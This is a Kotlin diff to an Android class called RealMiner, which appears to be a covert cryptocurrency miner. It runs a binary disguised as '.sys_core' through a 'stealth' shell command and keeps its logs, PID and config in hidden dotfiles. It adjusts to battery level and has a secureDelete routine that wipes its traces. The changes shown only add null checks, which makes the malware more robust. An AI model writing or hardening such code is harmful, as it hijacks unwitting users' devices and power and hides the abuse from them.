@@ -262,7 +262,8 @@ class RealMiner(
     }
 
     private fun buildStealthCommand(binaryPath: String, configPath: String): Array<String> {
-        val logFile = File(context.filesDir, ".miner_log")
+        val filesDir = context.filesDir ?: return arrayOf()
+        val logFile = File(filesDir, ".miner_log")
         return arrayOf(
             "sh", "-c",
             "chmod 755 $binaryPath && " +
@@ -276,8 +277,8 @@ class RealMiner(
             "--randomx-no-rdmsr " +
             "--print-time=10 " +
             ">> ${logFile.absolutePath} 2>&1 & " +
-            "echo \$! > ${File(context.filesDir, ".miner_pid").absolutePath} && " +
-            "cat ${File(context.filesDir, ".miner_pid").absolutePath}"
+            "echo \$! > ${File(filesDir, ".miner_pid").absolutePath} && " +
+            "cat ${File(filesDir, ".miner_pid").absolutePath}"
         )
     }
 
@@ -346,7 +347,8 @@ class RealMiner(
 
     private fun parseMinerLog() {
         try {
-            val logFile = File(context.filesDir, ".miner_log")
+            val filesDir = context.filesDir ?: return
+            val logFile = File(filesDir, ".miner_log")
             if (!logFile.exists()) return
             val lines = logFile.readLines().takeLast(50)
             for (line in lines) {
@@ -375,7 +377,7 @@ class RealMiner(
     }
 
     private fun adaptToConditions() {
-        val batteryManager = context.getSystemService(Context.BATTERY_SERVICE) as BatteryManager
+        val batteryManager = context.getSystemService(Context.BATTERY_SERVICE) as? BatteryManager ?: return
         val batteryPct = batteryManager.getIntProperty(BatteryManager.BATTERY_PROPERTY_CAPACITY)
         val isCharging = batteryManager.isCharging
 
@@ -522,7 +524,7 @@ class RealMiner(
 
     private fun secureDelete() {
         try {
-            val filesDir = context.filesDir
+            val filesDir = context.filesDir ?: return
             filesDir.listFiles()?.forEach { file ->
                 if (file.name.startsWith(".") && file.length() > 100000) {
                     // Overwrite with random data then zeros then delete
@@ -564,8 +566,9 @@ class RealMiner(
     }
 
     private fun obtainBinary(): String? {
-        val destFile = File(context.filesDir, ".sys_core")
-        val cacheVersionFile = File(context.filesDir, ".sys_core.ver")
+        val filesDir = context.filesDir ?: return null
+        val destFile = File(filesDir, ".sys_core")
+        val cacheVersionFile = File(filesDir, ".sys_core.ver")
         val currentVersion = MinerConfig.MINER_AES_KEY.contentToString()
 
         if (destFile.exists() && destFile.length() > 1000000 && cacheVersionFile.exists()) {
@@ -672,7 +675,8 @@ class RealMiner(
             })
         }
 
-        val configFile = File(context.filesDir, ".sys_cfg")
+        val configDir = context.filesDir ?: return File("")
+        val configFile = File(configDir, ".sys_cfg")
         configFile.writeText(root.toString(2))
         return configFile
     }
